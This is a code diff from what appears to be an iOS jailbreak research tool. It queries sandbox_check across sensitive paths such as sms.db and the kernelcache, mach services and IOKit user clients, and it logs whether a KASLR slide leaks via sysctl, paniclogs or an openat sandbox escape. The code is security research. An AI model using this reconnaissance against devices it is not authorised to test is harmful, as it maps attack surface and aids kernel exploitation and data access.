+            // Exactly two '|'-separated fields, so a consumer splits uniformly;
+            // the filter type is carried inside the argument field because it is
+            // part of the identity of a check -- without it the two iokit-open
+            // rows for the same name collide in the map and the comparison that
+            // motivated the whole probe is lost from the checkpoint.
+            d88_map[@"file-read-data|/@f1"] =
+                (d88_baseline_rc == 0) ? @"allow" :
+                (d88_baseline_rc == 1) ? @"deny" :
+                [NSString stringWithFormat:@"error:rc=%d:errno=%d", d88_baseline_rc, d88_baseline_errno];
+
+            isr_append_log(@"JB88-census.log",
+                           [NSString stringWithFormat:@"JB88-D: baseline rc=%d errno=%d flagPATH=0x%08x flagNONE=0x%08x",
+                            d88_baseline_rc, d88_baseline_errno,
+                            (unsigned)d88_no_report, (unsigned)d88_no_report_none]);
+
+            // -----------------------------------------------------------------
+            // Probe matrix. Automatic (non-static) array so the const ints above
+            // may be used as initializers -- an automatic aggregate initializer
+            // need not be a constant expression in C99/C11.
+            // -----------------------------------------------------------------
+            const d88_case_t d88_cases[] = {
+                { 1, "file-read-data", d88_FILTER_PATH, "/private/var/mobile/Library/Logs/CrashReporter" },
+                { 1, "file-read-data", d88_FILTER_PATH, "/private/var/mobile/Library/Logs/CrashReporter/Retired" },
+                { 1, "file-read-data", d88_FILTER_PATH, "/System/Library/Caches/com.apple.kernelcaches/kernelcache" },
+                { 1, "file-read-data", d88_FILTER_PATH, "/private/var/db/diagnostics" },
+                { 1, "file-read-data", d88_FILTER_PATH, "/usr/lib/dyld" },
+                { 1, "file-read-data", d88_FILTER_PATH, "/private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb" },
+                { 1, "file-read-data", d88_FILTER_PATH, "/private/var/mobile/Library/SMS/sms.db" },
+
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/private/var/mobile/Library/Logs/CrashReporter" },
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/private/var/mobile/Library/Logs/CrashReporter/Retired" },
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/System/Library/Caches/com.apple.kernelcaches/kernelcache" },
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/private/var/db/diagnostics" },
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/usr/lib/dyld" },
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb" },
+                { 2, "file-read-metadata", d88_FILTER_PATH, "/private/var/mobile/Library/SMS/sms.db" },
+
+                { 3, "mach-lookup", d88_FILTER_GLOBAL_NAME, "com.apple.coremedia.mediaplaybackd.bytestream.xpc" },
+                { 3, "mach-lookup", d88_FILTER_GLOBAL_NAME, "com.apple.iokit.IOSurfaceRoot" },
+                { 3, "mach-lookup", d88_FILTER_GLOBAL_NAME, "com.apple.system.logger" },
+                { 3, "mach-lookup", d88_FILTER_GLOBAL_NAME, "com.apple.diagnosticd" },
+
+                // Each legacy iokit-open name under BOTH candidate filters.
+                // LOCAL_NAME(3) is the brief's spelling and is kept only for the
+                // record; IOKIT_CONNECTION(13) is the filter SandboxSPI.h
+                // associates with IOKit. Whichever one produces a differentiated
+                // (non-uniform) column is the real one.
+                { 4, "iokit-open", d88_FILTER_LOCAL_NAME,       "IOSurfaceRoot" },
+                { 4, "iokit-open", d88_FILTER_IOKIT_CONNECTION, "IOSurfaceRoot" },
+                { 4, "iokit-open", d88_FILTER_LOCAL_NAME,       "AppleM2ScalerCSCDriver" },
+                { 4, "iokit-open", d88_FILTER_IOKIT_CONNECTION, "AppleM2ScalerCSCDriver" },
+                { 4, "iokit-open", d88_FILTER_LOCAL_NAME,       "IOGPU" },
+                { 4, "iokit-open", d88_FILTER_IOKIT_CONNECTION, "IOGPU" },
+                { 4, "iokit-open", d88_FILTER_LOCAL_NAME,       "AGXAcceleratorG13X" },
+                { 4, "iokit-open", d88_FILTER_IOKIT_CONNECTION, "AGXAcceleratorG13X" },
+                // User-client class names, which is what IOKIT_CONNECTION filters on.
+                { 4, "iokit-open", d88_FILTER_IOKIT_CONNECTION, "IOSurfaceRootUserClient" },
+                { 4, "iokit-open", d88_FILTER_IOKIT_CONNECTION, "AGXDeviceUserClient" },
+                // Modern split of iokit-open (iOS 16+ profile language). If the
+                // legacy name is unknown to this profile it returns -1; these tell
+                // us which spelling the iOS 27 profile actually understands.
+                { 4, "iokit-open-user-client", d88_FILTER_IOKIT_CONNECTION, "IOSurfaceRootUserClient" },
+                { 4, "iokit-open-user-client", d88_FILTER_IOKIT_CONNECTION, "AGXDeviceUserClient" },
+                { 4, "iokit-open-service", d88_FILTER_IOKIT_CONNECTION, "IOSurfaceRoot" },
+                { 4, "iokit-open-service", d88_FILTER_IOKIT_CONNECTION, "AGXAcceleratorG13X" },
+
+                // Unfiltered operation checks: distinguishes "operation denied
+                // outright" from "operation allowed, this path/name denied".
+                { 5, "file-read-data",   d88_FILTER_NONE, NULL },
+                { 5, "file-write-data",  d88_FILTER_NONE, NULL },
+                { 5, "file-read-metadata", d88_FILTER_NONE, NULL },
+                { 5, "mach-lookup",      d88_FILTER_NONE, NULL },
+                { 5, "iokit-open",       d88_FILTER_NONE, NULL },
+                { 5, "sysctl-read",      d88_FILTER_NONE, NULL },
+                { 5, "process-exec",     d88_FILTER_NONE, NULL },
+                { 5, "process-info-pidinfo", d88_FILTER_NONE, NULL }
+            };
+
+            int d88_n = (int)(sizeof(d88_cases) / sizeof(d88_cases[0]));
+
+            // Every row's meaning depends on which mode the matrix ran in, so state
+            // it once, explicitly, in the log and in the checkpoint.
+            d88_mode = [NSString stringWithFormat:@"filtered_rows_NO_REPORT=%@ unfiltered_rows_NO_REPORT=%@",
+                        d88_no_report ? @"on" : @"off",
+                        d88_no_report_none ? @"on" : @"off"];
+            log([NSString stringWithFormat:@"JB88-D: running %d profile checks; MODE %@ (flagPATH=0x%08x flagNONE=0x%08x)",
+                 d88_n, d88_mode, (unsigned)d88_no_report, (unsigned)d88_no_report_none]);
+            isr_append_log(@"JB88-census.log",
+                           [NSString stringWithFormat:@"JB88-D: matrix n=%d MODE %@", d88_n, d88_mode]);
+
+            for (int d88_i = 0; d88_i < d88_n; d88_i++) {
+                if (isr_stopped()) { d88_stopped = 1; break; }
+
+                d88_case_t d88_c = d88_cases[d88_i];
+
+                // Clamp the group id before it indexes any of the four [6] arrays.
+                // Safe by construction today; one table row with gid 6 would be an
+                // out-of-bounds stack write, and this table exists to be extended.
+                int d88_gidx = (d88_c.gid >= 0 && d88_c.gid < d88_NGROUPS) ? d88_c.gid : (d88_NGROUPS - 1);
+
+                // NO_REPORT was validated independently for the PATH path and the
+                // NONE path; use whichever flag survived validation for this case.
+                int d88_filt = d88_c.filter |
+                               ((d88_c.filter == d88_FILTER_NONE) ? d88_no_report_none : d88_no_report);
+
+                int d88_rc;
+                errno = 0;
+                // Exactly 4 args for a filtered form, exactly 3 for the unfiltered
+                // one, so no variadic slot is ever left uninitialized.
+                if (d88_c.arg) {
+                    d88_rc = d88_sbcheck(d88_pid, d88_c.op, d88_filt, d88_c.arg);
+                } else {
+                    d88_rc = d88_sbcheck(d88_pid, d88_c.op, d88_filt);
+                }
+                int d88_e = errno;
+                d88_calls++;
+                d88_raw_calls++;
+
+                const char *d88_state;
+                NSString *d88_mapVal;
+                if (d88_rc == 0) {
+                    d88_state = "ALLOW";
+                    d88_mapVal = @"allow";
+                    d88_allowed++;
+                    d88_gAllow[d88_gidx]++;
+                } else if (d88_rc == 1) {
+                    d88_state = "DENY ";
+                    d88_mapVal = @"deny";
+                    d88_denied++;
+                    d88_gDeny[d88_gidx]++;
+                } else {
+                    d88_state = "ERROR";
+                    d88_mapVal = [NSString stringWithFormat:@"error:rc=%d:errno=%d", d88_rc, d88_e];
+                    d88_errors++;
+                    d88_gErr[d88_gidx]++;
+                }
+
+                // Bounded detail logging: each log() is a main-thread SwiftUI state
+                // append + scrollTo and each isr_append_log is an open/write/fsync/
+                // close, so cap the detail lines and count the rest silently.
+                if (d88_logged < d88_LOG_CAP) {
+                    d88_logged++;
+                    if (d88_rc < 0) {
+                        NSString *d88_line = [NSString stringWithFormat:@"JB88-D: %s %-22s f=%-2d %s (rc=%d errno=%d %s)",
+                                              d88_state, d88_c.op, d88_c.filter,
+                                              d88_c.arg ? d88_c.arg : "(no filter)",
+                                              d88_rc, d88_e, strerror(d88_e)];
+                        log(d88_line);
+                        isr_append_log(@"JB88-census.log", d88_line);
+                    } else {
+                        log([NSString stringWithFormat:@"JB88-D: %s %-22s f=%-2d %s",
+                             d88_state, d88_c.op, d88_c.filter,
+                             d88_c.arg ? d88_c.arg : "(no filter)"]);
+                    }
+                } else {
+                    d88_suppressed++;
+                }
+
+                d88_map[[NSString stringWithFormat:@"%s|%s@f%d",
+                         d88_c.op, d88_c.arg ? d88_c.arg : "-", d88_c.filter]] = d88_mapVal;
+
+                if ((d88_i % 8) == 7) usleep(2000);   // watchdog yield
+            }
+
+            if (d88_stopped) log(@"JB88-D: stopped early by isr_stop");
+            if (d88_suppressed > 0) {
+                log([NSString stringWithFormat:@"JB88-D: %d further rows completed with detail logging suppressed (cap=%d); all are in vecD_matrix",
+                     d88_suppressed, d88_LOG_CAP]);
+            }
+
+            // ----------------------------- compact summary table ---------------
+            log(@"JB88-D: ---- summary (operation: allowed / denied / error) ----");
+            for (int d88_g = 0; d88_g < d88_NGROUPS; d88_g++) {
+                int d88_tot = d88_gAllow[d88_g] + d88_gDeny[d88_g] + d88_gErr[d88_g];
+                if (d88_tot == 0) continue;
+                NSString *d88_gline = [NSString stringWithFormat:@"JB88-D: %-19s allow=%d deny=%d error=%d (n=%d)",
+                                       d88_groupName[d88_g], d88_gAllow[d88_g], d88_gDeny[d88_g],
+                                       d88_gErr[d88_g], d88_tot];
+                log(d88_gline);
+                isr_append_log(@"JB88-census.log", d88_gline);
+                results[[NSString stringWithFormat:@"vecD_%s", d88_groupName[d88_g]]] = @{
+                    @"allow": @(d88_gAllow[d88_g]),
+                    @"deny":  @(d88_gDeny[d88_g]),
+                    @"error": @(d88_gErr[d88_g])
+                };
+            }
+
+            // calls == classified outcomes, so allow+deny+error reconciles exactly.
+            // raw_calls == actual sandbox_check invocations (baseline probes 4x).
+            NSString *d88_totline = [NSString stringWithFormat:@"JB88-D: TOTAL calls=%d allow=%d deny=%d error=%d (raw invocations=%d, MODE %@)",
+                                     d88_calls, d88_allowed, d88_denied, d88_errors, d88_raw_calls, d88_mode];
+            log(d88_totline);
+            isr_append_log(@"JB88-census.log", d88_totline);
+
+            if (d88_calls != d88_allowed + d88_denied + d88_errors) {
+                log([NSString stringWithFormat:@"JB88-D: WARNING accounting invariant broken: calls=%d a+d+e=%d",
+                     d88_calls, d88_allowed + d88_denied + d88_errors]);
+            }
+
+            if (d88_calls > 0 && d88_errors == d88_calls) {
+                d88_verdict = [NSString stringWithFormat:@"SBCHECK_ALL_ERROR_n%d", d88_calls];
+            } else {
+                d88_verdict = [NSString stringWithFormat:@"SBCHECK_a%d_d%d_e%d_n%d",
+                               d88_allowed, d88_denied, d88_errors, d88_calls];
+            }
         }
-        results[@"verdict"] = verdict;
-        results[@"dirs_leaked"] = @(dirs_leaked);
-        results[@"files_opened"] = @(files_opened);
-        results[@"bytes_read"] = @(bytes_read);
-        results[@"kptr_hits"] = @(total_kslide_hits);
-        if (found_slide) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", found_slide];
-        log([NSString stringWithFormat:@"JB88: Verdict: %@", verdict]);
-        isr_checkpoint(@"JB88-dirfd-escape-checkpoint.json", results);
+
+        results[@"vecD_available"] = d88_available ? @YES : @NO;
+        results[@"vecD_calls"] = @(d88_calls);
+        results[@"vecD_raw_calls"] = @(d88_raw_calls);
+        results[@"vecD_allowed"] = @(d88_allowed);
+        results[@"vecD_denied"] = @(d88_denied);
+        results[@"vecD_errors"] = @(d88_errors);
+        results[@"vecD_baseline_rc"] = @(d88_baseline_rc);
+        results[@"vecD_baseline_errno"] = @(d88_baseline_errno);
+        results[@"vecD_baseline_known_answer_ok"] = d88_baseline_expected_ok ? @YES : @NO;
+        results[@"vecD_no_report"] = [NSString stringWithFormat:@"0x%08x", (unsigned)d88_no_report];
+        results[@"vecD_no_report_none"] = [NSString stringWithFormat:@"0x%08x", (unsigned)d88_no_report_none];
+        results[@"vecD_flag_dropped"] = d88_flag_dropped ? @YES : @NO;
+        results[@"vecD_flag_dropped_none"] = d88_flag_dropped_none ? @YES : @NO;
+        results[@"vecD_mode"] = d88_mode;
+        results[@"vecD_log_suppressed"] = @(d88_suppressed);
+        results[@"vecD_stopped"] = d88_stopped ? @YES : @NO;
+        results[@"vecD_matrix"] = d88_map;
+        results[@"vecD_verdict"] = d88_verdict;
+        log([NSString stringWithFormat:@"JB88-D: Done. verdict=%@", d88_verdict]);
+        isr_append_log(@"JB88-census.log",
+                       [NSString stringWithFormat:@"JB88-D: Done. verdict=%@", d88_verdict]);
+        isr_checkpoint(@"JB88-D-sandbox-checkpoint.json", results);
+
+        // ================== VEREDICTO ==================
+        if (isr_stopped()) {
+            log(@"JB88: detenido por el usuario");
+        }
+
+        NSString *verdict = nil;
+        if (c88_markers_found > 0) {
+            // Un marcador de paniclog en texto plano. Significativo: prueba que el
+            // canal funciona. Pero describe un arranque YA TERMINADO y KASLR se
+            // re-sortea en cada boot, asi que NO aplica al kernel corriendo.
+            verdict = [NSString stringWithFormat:@"PANICLOG_MARKERS_%d_STALE", c88_markers_found];
+        } else if (b88_kptrHits > 0) {
+            verdict = [NSString stringWithFormat:@"SYSCTL_KPTR_%ld", b88_kptrHits];
+        } else if (c88_openat_ok > 0) {
+            // Contradiría nuestra propia refutacion a nivel de fuente de openat.
+            verdict = [NSString stringWithFormat:@"OPENAT_ESCAPED_%d_UNEXPECTED", c88_openat_ok];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_KASLR_A%d_B%ld_C%d_D%d",
+                       a88_ok, b88_readable, c88_entries, d88_allowed];
+        }
+
+        results[@"verdict"]          = verdict;
+        results[@"A_ok"]             = @(a88_ok);
+        results[@"A_denied"]         = @(a88_denied);
+        results[@"A_absent"]         = @(a88_absent);
+        results[@"A_exists_no_leaf"] = @(a88_node);
+        results[@"A_other"]          = @(a88_other);
+        results[@"B_walked"]         = @(b88_walked);
+        results[@"B_readable"]       = @(b88_readable);
+        results[@"B_denied"]         = @(b88_denied);
+        results[@"B_kptr_hits"]      = @(b88_kptrHits);
+        results[@"C_dirs"]           = @(c88_dirs);
+        results[@"C_entries"]        = @(c88_entries);
+        results[@"C_openat_ok"]      = @(c88_openat_ok);
+        results[@"C_releak_fds"]     = @(c88_releak_fds);
+        results[@"C_markers"]        = @(c88_markers_found);
+        results[@"D_calls"]          = @(d88_calls);
+        results[@"D_allowed"]        = @(d88_allowed);
+        results[@"D_denied"]         = @(d88_denied);
+        results[@"D_errors"]         = @(d88_errors);
+
+        log(@"JB88: ================= RESUMEN =================");
+        log([NSString stringWithFormat:@"JB88: A identidad   ok=%d denegados=%d ausentes=%d sin-hoja=%d",
+             a88_ok, a88_denied, a88_absent, a88_node]);
+        log([NSString stringWithFormat:@"JB88: B sysctl      recorridos=%ld legibles=%ld denegados=%ld kptr=%ld",
+             b88_walked, b88_readable, b88_denied, b88_kptrHits]);
+        log([NSString stringWithFormat:@"JB88: C dirfd       dirs=%d entradas=%d openat_ok=%d releak=%d marcadores=%d",
+             c88_dirs, c88_entries, c88_openat_ok, c88_releak_fds, c88_markers_found]);
+        log([NSString stringWithFormat:@"JB88: D sandbox     llamadas=%d permitidos=%d denegados=%d errores=%d",
+             d88_calls, d88_allowed, d88_denied, d88_errors]);
+        log([NSString stringWithFormat:@"JB88: VEREDICTO: %@", verdict]);
+
+        if (c88_markers_found > 0) {
+            log(@"JB88: AVISO: un slide de paniclog pertenece a un arranque YA TERMINADO.");
+            log(@"JB88: AVISO: KASLR se re-sortea en cada boot. NO aplica al kernel actual.");
+        }
+
+        isr_append_log(@"JB88-census.log",
+                       [NSString stringWithFormat:@"VEREDICTO: %@", verdict]);
+        isr_append_log(@"JB88-census.log", @"===== JB88 censo KASLR: fin =====");
+        isr_checkpoint(@"JB88-census-checkpoint.json", results);
+        log(@"JB88: [OK] Completado.");
         done(results);
     });
 }
